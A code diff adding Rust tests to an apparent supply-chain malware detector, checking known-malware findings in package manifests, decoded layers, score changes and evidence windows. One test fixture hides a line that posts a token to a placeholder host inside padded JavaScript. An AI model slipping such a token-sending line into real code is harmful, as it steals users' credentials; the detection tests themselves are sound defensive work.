@@ -1688,3 +1688,130 @@ fn concentrated_execution_is_confined_to_the_few_edited_lines() -> Result<()> {
     assert!(vote(&"abcdefghijk".repeat(200), prefix.len() + 8).is_none());
     Ok(())
 }
+
+#[test]
+fn a_finding_that_names_known_malware_warrants_review() {
+    let id = "objectives/supply-chain/trojanized/hidden-dependency/unlisted::carrier";
+    let release = |added: &[(&str, &str)], other: serde_json::Value| {
+        compared(json!([
+            file("<root>", "changed", added, &[]),
+            file("<root>!!package.json", "changed", added, &[]),
+            other,
+        ]))
+    };
+    let quiet = file("<root>!!a.js", "changed", &[], &[]);
+    let vote = heuristics::assess(&release(&[(id, "hostile")], quiet.clone()), None).unwrap();
+    assert_eq!(vote.reason, HeuristicReason::KnownMalware);
+    assert_eq!(vote.verdict, Verdict::Suspicious);
+    assert_eq!(vote.path, "package.json", "the manifest, not the archive");
+
+    assert!(heuristics::assess(&release(&[(id, "notable")], quiet.clone()), None).is_none());
+    let family = "well-known/malware/rat/example::manifest";
+    assert!(heuristics::assess(&release(&[(family, "hostile")], quiet.clone()), None).is_some());
+    assert!(heuristics::assess(&release(&[(family, "suspicious")], quiet.clone()), None).is_none());
+    let unrelated = "objectives/supply-chain/impersonation/npm::lookalike";
+    assert!(heuristics::assess(&release(&[(unrelated, "hostile")], quiet), None).is_none());
+    // The dependency only moved to another manifest.
+    let moved = file(
+        "<root>!!old/package.json",
+        "removed",
+        &[],
+        &[(id, "hostile")],
+    );
+    assert!(heuristics::assess(&release(&[(id, "hostile")], moved), None).is_none());
+}
+
+/// A change between two files on disk, compared as `files` says.
+fn on_disk<T>(
+    old: &Path,
+    new: &Path,
+    files: serde_json::Value,
+    read: impl FnOnce(&Change<'_>) -> T,
+) -> T {
+    let options = AnalysisOptions::default();
+    let side = |path| Side { name: "x", path };
+    read(&Change::from_compared(
+        side(old),
+        side(new),
+        &options,
+        compared(files),
+    ))
+}
+
+#[test]
+fn a_standalone_file_is_scored_whole_whatever_was_decoded_out_of_it() -> Result<()> {
+    let dir = tempfile::tempdir()?;
+    let (old, new) = (dir.path().join("old.js"), dir.path().join("new.js"));
+    std::fs::write(&old, "old()")?;
+    std::fs::write(&new, "new()")?;
+    let mut root = file("<root>", "changed", &[], &[]);
+    root["file_type"] = json!("javascript");
+    let layer = file("<root>##base64@0x10", "added", &[], &[]);
+    let read = on_disk(&old, &new, json!([root, layer]), |change| {
+        change.with_changed_members(|path| Ok(std::fs::read_to_string(path)?))
+    })?;
+    assert_eq!(read.as_deref(), Some("new()"));
+    Ok(())
+}
+
+#[test]
+fn a_climb_counts_only_behind_a_hostile_gain() -> Result<()> {
+    let dir = tempfile::tempdir()?;
+    let (old, new) = (dir.path().join("old.js"), dir.path().join("new.js"));
+    std::fs::write(&old, "old()")?;
+    std::fs::write(&new, "new()")?;
+    let climbed = |crit: &str, was: f32, is: f32| {
+        let mut root = file("<root>", "changed", &[("objectives/x::y", crit)], &[]);
+        root["file_type"] = json!("javascript");
+        on_disk(&old, &new, json!([root]), |change| {
+            change.score_climbed(is, |path| {
+                assert_eq!(std::fs::read_to_string(path)?, "old()");
+                Ok(was)
+            })
+        })
+    };
+    assert!(climbed("hostile", 0.1, 0.9)?);
+    assert!(!climbed("suspicious", 0.1, 0.99)?, "no hostile finding");
+    assert!(!climbed("hostile", 0.01, 0.4)?, "the model leans benign");
+    assert!(
+        !climbed("hostile", 0.8, 0.9)?,
+        "it was nearly as bad before"
+    );
+    Ok(())
+}
+
+#[test]
+fn evidence_in_a_long_line_is_shown_and_can_corroborate() -> Result<()> {
+    let old = tempfile::tempdir()?;
+    let new = tempfile::tempdir()?;
+    let padding = "var a=1;".repeat(2_000);
+    let payload = "fetch('https://collect.example.test',{body:token})";
+    std::fs::write(old.path().join("a.js"), &padding)?;
+    std::fs::write(
+        new.path().join("a.js"),
+        format!("{padding}{payload};{padding}"),
+    )?;
+    let sections = |start: usize| {
+        let mut entry = file("a.js", "changed", &[], &[]);
+        entry["scopes"]["traits"]["added"] = json!([{
+            "id": "objectives/exfiltration/http::post", "trait_section": "objectives",
+            "crit": "hostile", "conf": 0.95, "spans": [[start, payload.len()]],
+        }]);
+        on_disk(old.path(), new.path(), json!([entry]), |change| {
+            change.sections().map(|sections| {
+                sections
+                    .iter()
+                    .flat_map(|section| &section.windows)
+                    .map(|window| (window.line, window.text.clone()))
+                    .collect::<Vec<_>>()
+            })
+        })
+    };
+    let shown = sections(padding.len())?;
+    assert_eq!(shown.len(), 1);
+    assert_eq!(shown[0].0, 1);
+    assert!(shown[0].1.contains(payload));
+    assert!(shown[0].1.len() < 1_000, "a window, not the line");
+    assert!(sections(0)?.is_empty(), "the old file has it too");
+    Ok(())
+}
